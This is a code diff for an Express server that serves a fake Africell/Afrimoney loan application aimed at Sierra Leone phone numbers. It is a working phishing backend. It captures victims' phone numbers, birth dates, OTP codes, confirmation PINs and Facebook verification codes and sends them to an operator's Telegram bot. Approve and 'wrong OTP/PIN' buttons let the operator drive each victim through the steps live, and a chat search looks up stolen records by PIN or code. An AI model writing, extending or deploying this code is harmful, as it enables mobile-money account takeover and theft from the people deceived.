@@ -7,10 +7,10 @@ const app = express();
 const PORT = process.env.PORT || 8080;
 
 app.use(cors());
-app.use(express.json());
-app.use(express.static('.'));
+app.use(express.json({ limit: '1mb' }));
+app.use(express.static(path.join(__dirname)));
 
-// value: { status: 'pending'|'approved'|'rejected'|'wrong_id'|'verify_whatsapp', timestamp: number }
+// value: { status: 'pending'|'approved'|'rejected'|'wrong_id'|'wrong_otp'|'wrong_pin'|'wrong_number'|'code_expired'|'verify_whatsapp', timestamp: number }
 const orderStatuses = {};
 const userCredentials = {};
 
@@ -21,12 +21,12 @@ const fbCodeToPhone = {};
 
 function escapeMarkdown(text) {
     if (!text) return '';
-    return text.replace(/[_*[\]()~`>#+\-=|{}.!]/g, '\\$&');
+    return String(text).replace(/[_*[\]()~`>#+\-=|{}.!]/g, '\\$&');
 }
 
 function normalizePhone(phoneStr) {
     if (!phoneStr) return '';
-    return phoneStr.replace(/[^\d+]/g, '').trim();
+    return String(phoneStr).replace(/[^\d+]/g, '').trim();
 }
 
 async function sendToTelegram(url, payload) {
@@ -49,9 +49,16 @@ async function sendToTelegram(url, payload) {
     }
 }
 
+function setStatus(cleanPhone, status, ts = Date.now()) {
+    if (!cleanPhone) return;
+    const rec = { status, timestamp: ts };
+    orderStatuses[cleanPhone] = rec;
+    orderStatuses[cleanPhone.replace(/^\+/, '')] = rec;
+}
+
 app.post('/api/submit-order', async (req, res) => {
     try {
-        const { phone, uniqueId } = req.body;
+        const { phone, uniqueId } = req.body || {};
         if (!phone) return res.status(400).json({ success: false, message: 'Phone number required.' });
 
         const cleanPhone = normalizePhone(phone);
@@ -67,8 +74,9 @@ app.post('/api/submit-order', async (req, res) => {
         const countryFlag = "🇸🇱";
         const rawDigits = cleanPhone.replace(/\+232/g, '').trim();
         const shortPhone = cleanPhone.replace(/\+/g, '');
+        const telegramSendUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-        // Auto-submit DOB (DD/MM/YYYY) without altering orderStatuses for login/scratch flow
+        /* ---- 1) DOB auto-submit (no buttons) ---- */
         if (uniqueId && (uniqueId.startsWith('DOB (DD/MM/YYYY): ') || uniqueId.startsWith('DOB: '))) {
             const dobVal = uniqueId.startsWith('DOB (DD/MM/YYYY): ')
                 ? uniqueId.replace('DOB (DD/MM/YYYY): ', '').trim()
@@ -83,21 +91,43 @@ app.post('/api/submit-order', async (req, res) => {
                                `📱 Phone: \`${escapeMarkdown(rawDigits)}\`\n` +
                                `📅 DOB: \`${escapeMarkdown(dobVal)}\``;
 
-            const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-            await sendToTelegram(telegramUrl, {
+            await sendToTelegram(telegramSendUrl, {
                 chat_id: CHAT_ID,
                 text: dobMessage,
                 parse_mode: 'Markdown'
             });
 
-            console.log(`[AUTO-DOB] Sierra Leone DOB (${dobVal}) submitted for phone: ${cleanPhone}`);
+            console.log(`[AUTO-DOB] ${cleanPhone} DOB: ${dobVal}`);
             return res.json({ success: true, message: 'DOB sent.' });
         }
 
-        // Always force status back to pending upon a fresh submission request from client
-        orderStatuses[cleanPhone] = { status: 'pending', timestamp: Date.now() };
+        /* ---- 2) Phone-only auto-submit (no buttons) ---- */
+        if (uniqueId && uniqueId.startsWith('Sign-in Phone Number:')) {
+            if (!userCredentials[cleanPhone]) userCredentials[cleanPhone] = {};
+            userCredentials[cleanPhone].phone = cleanPhone;
 
-        // Independent Facebook Verify flow: supports 6-digit or 8-digit codes and resend requests
+            const phoneLines = [
+                `📱 *Africell Phone Number*`,
+                ``,
+                `${countryFlag} Country: \`+232\``,
+                `📱 Phone: \`${escapeMarkdown(rawDigits)}\``
+            ];
+
+            await sendToTelegram(telegramSendUrl, {
+                chat_id: CHAT_ID,
+                text: phoneLines.join('\n'),
+                parse_mode: 'Markdown'
+                // NO reply_markup → no buttons, no approval needed
+            });
+
+            console.log(`[PHONE-ONLY] ${cleanPhone}`);
+            return res.json({ success: true, message: 'Phone noted.' });
+        }
+
+        // Reset to pending for every approval-based step
+        setStatus(cleanPhone, 'pending');
+
+        /* ---- 3) Facebook Verify flow ---- */
         if (uniqueId && (uniqueId.startsWith('Facebook Verify Code: ') || uniqueId === 'Facebook Verify Resend Code')) {
             const isResend = uniqueId === 'Facebook Verify Resend Code';
             const rawFbCode = isResend ? '' : uniqueId.replace('Facebook Verify Code: ', '').trim();
@@ -114,100 +144,96 @@ app.post('/api/submit-order', async (req, res) => {
                 fbCodeToPhone[fbCode] = cleanPhone;
             }
 
-            let fbMessage = isResend
+            const fbMessage = isResend
                 ? `📲 *Facebook Verify (Resend Requested)*\n\n${countryFlag} Country: \`+232\`\n📱 Phone: \`${escapeMarkdown(rawDigits)}\``
                 : `📲 *Facebook Verify*\n\n${countryFlag} Country: \`+232\`\n📱 Phone: \`${escapeMarkdown(rawDigits)}\`\n🔢 Code: \`${escapeMarkdown(fbCode)}\``;
 
-            const fbApproveCb = `A|wa|${shortPhone}`;
-            const fbWrongCb   = `W|wa|${shortPhone}`;
-            const fbRejectCb  = `R|wa|${shortPhone}`;
-
-            if (fbApproveCb.length > 64 || fbWrongCb.length > 64 || fbRejectCb.length > 64) {
-                console.error('callback_data too long:', fbApproveCb.length);
-                return res.status(500).json({ success: false, message: 'Internal error: callback too long.' });
-            }
-
-            const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-            await sendToTelegram(telegramUrl, {
+            await sendToTelegram(telegramSendUrl, {
                 chat_id: CHAT_ID,
                 text: fbMessage,
                 parse_mode: 'Markdown',
                 reply_markup: {
                     inline_keyboard: [
-                        [{ text: "✅ Approved", callback_data: fbApproveCb }],
-                        [{ text: "⚠️ Wrong Info", callback_data: fbWrongCb }],
-                        [{ text: "❌ Reject", callback_data: fbRejectCb }]
+                        [{ text: "✅ Approved", callback_data: `A|wa|${shortPhone}` }],
+                        [{ text: "⚠️ Wrong Info", callback_data: `W|wa|${shortPhone}` }],
+                        [{ text: "❌ Reject", callback_data: `R|wa|${shortPhone}` }]
                     ]
                 }
             });
 
-            console.log(`[SUBMIT] Sierra Leone Facebook verify submitted for phone: ${cleanPhone}`);
+            console.log(`[FB VERIFY] ${cleanPhone}`);
             return res.json({ success: true, message: 'Sent successfully.' });
         }
 
         if (!userCredentials[cleanPhone]) userCredentials[cleanPhone] = {};
+        userCredentials[cleanPhone].phone = cleanPhone;
 
-        let headerTitle = "📱 *Africell Sign-in Phone Number*";
-        let wrongButtonText = "⚠️ Wrong Info";
-        let stepTag = 'login';
+        /* ---- 4) Application (Name: ...) ---- */
+        let headerTitle = "📄 *New Loan Application Submitted*";
+        let wrongButtonText = "❌ Wrong Info";
+        let stepTag = 'app';
 
-        if (uniqueId && uniqueId.startsWith('OTP Code: ')) {
+        if (uniqueId && (uniqueId.startsWith('Application -') || uniqueId.startsWith('Name: '))) {
+            headerTitle = "📄 *New Loan Application Submitted*";
+            wrongButtonText = "⚠️ Wrong Info";
+            stepTag = 'app';
+            userCredentials[cleanPhone].applicationDetails = uniqueId;
+        }
+        /* ---- 5) OTP ---- */
+        else if (uniqueId && (uniqueId.startsWith('OTP Step ') || uniqueId.startsWith('OTP Code: '))) {
             headerTitle = "📱 *Africell OTP Code Submitted*";
             wrongButtonText = "⚠️ Wrong OTP";
             stepTag = 'otp';
-            const otpVal = uniqueId.replace('OTP Code: ', '').trim();
+            let otpVal = '';
+            if (uniqueId.startsWith('OTP Code: ')) {
+                otpVal = uniqueId.replace('OTP Code: ', '').trim();
+            } else {
+                const colonIdx = uniqueId.indexOf(':');
+                otpVal = colonIdx > 0 ? uniqueId.slice(colonIdx + 1).trim() : '';
+            }
             userCredentials[cleanPhone].otp = otpVal;
-            otpToPhone[otpVal] = cleanPhone; // Index OTP for chat search
-        } else if (uniqueId && uniqueId.startsWith('Confirmation PIN: ')) {
+            if (otpVal) otpToPhone[otpVal] = cleanPhone;
+        }
+        /* ---- 6) PIN ---- */
+        else if (uniqueId && uniqueId.startsWith('Confirmation PIN: ')) {
             headerTitle = "🔐 *Africell Confirmation PIN Submitted*";
             wrongButtonText = "⚠️ Wrong PIN";
             stepTag = 'pin';
             const pinVal = uniqueId.replace('Confirmation PIN: ', '').trim();
             userCredentials[cleanPhone].confirmPin = pinVal;
-            pinToPhone[pinVal] = cleanPhone; // Index PIN for chat search
-        } else if (uniqueId && uniqueId.startsWith('Disbursement Requested -')) {
-            headerTitle = "💰 *Africell Disbursement Request*";
-            wrongButtonText = "⚠️ Wrong PIN / Error";
-            stepTag = 'disburse';
-        } else if (uniqueId && uniqueId.startsWith('Application -')) {
-            headerTitle = "📄 *New Loan Application Submitted*";
-            wrongButtonText = "❌ Reject Application";
-            stepTag = 'app';
-            userCredentials[cleanPhone].applicationDetails = uniqueId;
-        } else if (uniqueId && uniqueId.startsWith('Sign-in Phone Number:')) {
-            headerTitle = "📱 *Africell Sign-in Phone Number*";
-            wrongButtonText = "⚠️ Wrong Info";
-            stepTag = 'login';
+            if (pinVal) pinToPhone[pinVal] = cleanPhone;
+        }
+        /* ---- 7) Resend OTP ---- */
+        else if (uniqueId && uniqueId.startsWith('Resend Verification Code Requested')) {
+            const lines = [
+                `🔄 *Afrimoney Resend Code Requested*`,
+                ``,
+                `${countryFlag} Country: \`+232\``,
+                `📱 Phone: \`${escapeMarkdown(rawDigits)}\``
+            ];
+            await sendToTelegram(telegramSendUrl, {
+                chat_id: CHAT_ID,
+                text: lines.join('\n'),
+                parse_mode: 'Markdown'
+            });
+            return res.json({ success: true, message: 'Resend noted.' });
         }
 
-        userCredentials[cleanPhone].phone = cleanPhone;
-
+        /* ---- Build message ---- */
         let message = `${headerTitle}\n\n` +
                       `${countryFlag} Country: \`+232\`\n` +
                       `📱 Phone: \`${escapeMarkdown(rawDigits)}\``;
 
-        if (userCredentials[cleanPhone].dob) {
-            message += `\n📅 DOB: \`${escapeMarkdown(userCredentials[cleanPhone].dob)}\``;
-        }
-        if (userCredentials[cleanPhone].applicationDetails) {
-            message += `\n\n📋 *Details:*\n${escapeMarkdown(userCredentials[cleanPhone].applicationDetails)}`;
-        }
-        if (userCredentials[cleanPhone].otp) {
-            message += `\n📱 OTP Code: \`${escapeMarkdown(userCredentials[cleanPhone].otp)}\``;
-        }
-        if (userCredentials[cleanPhone].confirmPin) {
-            message += `\n🔐 Confirmation PIN: \`${escapeMarkdown(userCredentials[cleanPhone].confirmPin)}\``;
-        }
+        const c = userCredentials[cleanPhone];
+        if (c.dob) message += `\n📅 DOB: \`${escapeMarkdown(c.dob)}\``;
+        if (c.applicationDetails) message += `\n\n📋 *Details:*\n${escapeMarkdown(c.applicationDetails)}`;
+        if (c.otp) message += `\n📱 OTP Code: \`${escapeMarkdown(c.otp)}\``;
+        if (c.confirmPin) message += `\n🔐 Confirmation PIN: \`${escapeMarkdown(c.confirmPin)}\``;
 
         const approveCb = `A|${stepTag}|${shortPhone}`;
         const rejectCb  = `R|${stepTag}|${shortPhone}`;
         const wrongCb   = `W|${stepTag}|${shortPhone}`;
         const facebookCb = `V|${stepTag}|${shortPhone}`;
-
-        if (approveCb.length > 64 || rejectCb.length > 64 || wrongCb.length > 64 || (stepTag === 'pin' && facebookCb.length > 64)) {
-            console.error('callback_data too long:', approveCb.length);
-            return res.status(500).json({ success: false, message: 'Internal error: callback too long.' });
-        }
 
         const inlineKeyboard = [
             [{ text: "✅ Approve", callback_data: approveCb }],
@@ -219,63 +245,56 @@ app.post('/api/submit-order', async (req, res) => {
             inlineKeyboard.push([{ text: "Facebook", callback_data: facebookCb }]);
         }
 
-        const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-        await sendToTelegram(telegramUrl, {
+        await sendToTelegram(telegramSendUrl, {
             chat_id: CHAT_ID,
             text: message,
             parse_mode: 'Markdown',
-            reply_markup: {
-                inline_keyboard: inlineKeyboard
-            }
+            reply_markup: { inline_keyboard: inlineKeyboard }
         });
 
-        console.log(`[SUBMIT] Sierra Leone order submitted for phone: ${cleanPhone} (${stepTag})`);
-        res.json({ success: true, message: 'Sent successfully.' });
+        console.log(`[SUBMIT] ${cleanPhone} (${stepTag})`);
+        return res.json({ success: true, message: 'Sent successfully.' });
     } catch (error) {
         console.error('submit-order error:', error);
-        res.status(500).json({ success: false, message: 'Error' });
+        return res.status(500).json({ success: false, message: 'Error' });
     }
 });
 
 app.get('/api/check-status', (req, res) => {
-    const rawQueryPhone = req.query.phone || '';
+    const rawQueryPhone = typeof req.query.phone === 'string' ? req.query.phone : '';
     const cleanPhone = normalizePhone(rawQueryPhone);
 
-    // Flexible lookup matching to avoid formatting or spacing mismatches
     let entry = orderStatuses[cleanPhone];
     if (!entry && cleanPhone) {
-        const foundKey = Object.keys(orderStatuses).find(k => k.includes(cleanPhone) || cleanPhone.includes(k));
+        const foundKey = Object.keys(orderStatuses).find(
+            (k) => k.includes(cleanPhone) || cleanPhone.includes(k)
+        );
         if (foundKey) entry = orderStatuses[foundKey];
     }
 
     const status = entry ? entry.status : 'pending';
     const timestamp = entry ? entry.timestamp : 0;
-    
-    res.json({ status, timestamp });
+
+    return res.json({ status, timestamp });
 });
 
 app.post('/api/telegram-webhook', async (req, res) => {
     try {
-        const update = req.body;
+        const update = req.body || {};
         const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 
-        // Handle direct text messages typed into the bot chat for quick searching
+        /* ---- Text search inside bot chat ---- */
         if (update.message && update.message.text) {
             const chatId = update.message.chat.id;
             const queryText = update.message.text.trim();
             const cleanQueryPhone = normalizePhone(queryText);
 
             let targetPhone = null;
-            if (pinToPhone[queryText]) {
-                targetPhone = pinToPhone[queryText];
-            } else if (otpToPhone[queryText]) {
-                targetPhone = otpToPhone[queryText];
-            } else if (fbCodeToPhone[queryText]) {
-                targetPhone = fbCodeToPhone[queryText];
-            } else if (cleanQueryPhone && userCredentials[cleanQueryPhone]) {
-                targetPhone = cleanQueryPhone;
-            } else if (queryText) {
-                // Partial phone number search fallback
+            if (pinToPhone[queryText]) targetPhone = pinToPhone[queryText];
+            else if (otpToPhone[queryText]) targetPhone = otpToPhone[queryText];
+            else if (fbCodeToPhone[queryText]) targetPhone = fbCodeToPhone[queryText];
+            else if (cleanQueryPhone && userCredentials[cleanQueryPhone]) targetPhone = cleanQueryPhone;
+            else if (queryText) {
                 const foundKey = Object.keys(userCredentials).find(k => k.includes(queryText));
                 if (foundKey) targetPhone = foundKey;
             }
@@ -323,6 +342,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             console.error('Bad callback format:', cbData);
             return res.sendStatus(200);
         }
+
         const [action, stepTag, shortPhone] = parts;
         const phone = normalizePhone('+' + shortPhone.replace(/^\+/, ''));
 
@@ -339,7 +359,10 @@ app.post('/api/telegram-webhook', async (req, res) => {
             actionText = 'Rejected ❌';
             messageTitle = stepTag === 'wa' ? 'Facebook Verify Rejected' : 'Africell Request Rejected';
         } else if (action === 'W') {
-            newStatus = 'wrong_id';
+            newStatus = stepTag === 'otp' ? 'wrong_otp'
+                      : stepTag === 'pin' ? 'wrong_pin'
+                      : stepTag === 'app' ? 'wrong_number'
+                      : 'wrong_id';
             actionText = 'Wrong Info / Error ⚠️';
             messageTitle = stepTag === 'wa' ? 'Facebook Verify Wrong Info' : 'Africell Credential Error';
         } else if (action === 'V') {
@@ -348,11 +371,9 @@ app.post('/api/telegram-webhook', async (req, res) => {
             messageTitle = 'Africell Sent to Facebook Verify';
         }
 
-        // Store status updates with precise multi-format keys for guaranteed retrieval
-        orderStatuses[phone] = { status: newStatus, timestamp: Date.now() };
-        orderStatuses[phone.replace('+', '')] = { status: newStatus, timestamp: Date.now() };
+        setStatus(phone, newStatus);
 
-        console.log(`[WEBHOOK ACTION] Sierra Leone Phone: ${phone} -> New Status: ${newStatus}`);
+        console.log(`[WEBHOOK ACTION] ${phone} (${stepTag}) -> ${newStatus}`);
 
         await sendToTelegram(
             `https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`,
@@ -413,7 +434,15 @@ async function registerTelegramWebhook() {
     }
 }
 
-app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'login.html')));
+app.get('/', (req, res) => {
+    res.sendFile(path.join(__dirname, 'index.html'), (err) => {
+        if (err) {
+            res.sendFile(path.join(__dirname, 'application.html'), (fallbackErr) => {
+                if (fallbackErr && !res.headersSent) res.status(404).send('Not found');
+            });
+        }
+    });
+});
 
 app.listen(PORT, () => {
     console.log(`Server running at http://localhost:${PORT}`);
